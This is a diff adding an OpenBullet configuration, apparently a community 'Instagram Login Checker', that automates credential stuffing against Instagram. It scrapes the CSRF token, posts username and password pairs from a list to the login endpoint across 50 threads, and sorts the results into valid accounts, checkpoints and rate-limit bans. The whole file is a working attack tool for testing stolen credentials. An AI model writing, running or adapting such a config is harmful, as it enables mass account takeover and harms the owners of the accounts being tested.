@@ -1,0 +1,117 @@
+{
+  "info": {
+    "name": "Instagram Login Checker",
+    "author": "OpenBullet Community",
+    "version": "1.0",
+    "description": "Checks Instagram login credentials with CSRF protection"
+  },
+  "settings": {
+    "maxConcurrentThreads": 50,
+    "requestTimeout": 20000,
+    "readResponseTimeout": 20000,
+    "maxRedirects": 5,
+    "followRedirects": true,
+    "absoluteTimeout": 30000
+  },
+  "blocks": [
+    {
+      "id": "get_csrf",
+      "type": "HttpRequest",
+      "label": "Get CSRF Token",
+      "url": "https://www.instagram.com/",
+      "method": "GET",
+      "headers": {
+        "User-Agent": "<USERAGENT>",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.5",
+        "Accept-Encoding": "gzip, deflate, br",
+        "Connection": "keep-alive",
+        "Upgrade-Insecure-Requests": "1"
+      },
+      "expectedStatus": 200,
+      "followRedirects": true
+    },
+    {
+      "id": "parse_csrf",
+      "type": "Parse",
+      "label": "Extract CSRF Token",
+      "input": "<SOURCE>",
+      "pattern": "csrf_token[\"\\s]*:[\\s\"]*([^\"',\\s}]+)",
+      "output": "CSRF_TOKEN"
+    },
+    {
+      "id": "login_request",
+      "type": "HttpRequest",
+      "label": "Login Attempt",
+      "url": "https://www.instagram.com/accounts/login/ajax/",
+      "method": "POST",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded",
+        "X-CSRFToken": "<CSRF_TOKEN>",
+        "X-Instagram-AJAX": "1",
+        "X-IG-App-ID": "936619743392459",
+        "X-IG-WWW-Claim": "hmac.AR0Pl...",
+        "User-Agent": "<USERAGENT>",
+        "Accept": "*/*",
+        "Accept-Language": "en-US,en;q=0.9",
+        "Accept-Encoding": "gzip, deflate, br",
+        "X-Requested-With": "XMLHttpRequest",
+        "Origin": "https://www.instagram.com",
+        "Connection": "keep-alive",
+        "Referer": "https://www.instagram.com/"
+      },
+      "body": "enc_password=#pwd=<PASSWORD>:<TIMESTAMP>&username=<USERNAME>",
+      "expectedStatus": 200
+    },
+    {
+      "id": "parse_response",
+      "type": "Parse",
+      "label": "Parse Login Response",
+      "input": "<SOURCE>",
+      "pattern": "\"authenticated\"\\s*:\\s*(true|false)",
+      "output": "AUTH_STATUS"
+    },
+    {
+      "id": "check_success",
+      "type": "KeyCheck",
+      "label": "Check Login Success",
+      "input": "<AUTH_STATUS>",
+      "key": "true",
+      "mode": "CONTAINS",
+      "success": true
+    },
+    {
+      "id": "check_checkpoint",
+      "type": "KeyCheck",
+      "label": "Check for Checkpoint",
+      "input": "<SOURCE>",
+      "key": "checkpoint_required",
+      "mode": "CONTAINS",
+      "success": false,
+      "custom": "checkpoint"
+    },
+    {
+      "id": "check_rate_limit",
+      "type": "KeyCheck",
+      "label": "Check Rate Limit",
+      "input": "<SOURCE>",
+      "key": "rate_limit",
+      "mode": "CONTAINS",
+      "ban": true
+    }
+  ],
+  "dataSettings": {
+    "dataRules": [
+      {
+        "name": "USERNAME",
+        "type": "String",
+        "required": true
+      },
+      {
+        "name": "PASSWORD",
+        "type": "String",
+        "required": true
+      }
+    ]
+  }
+}
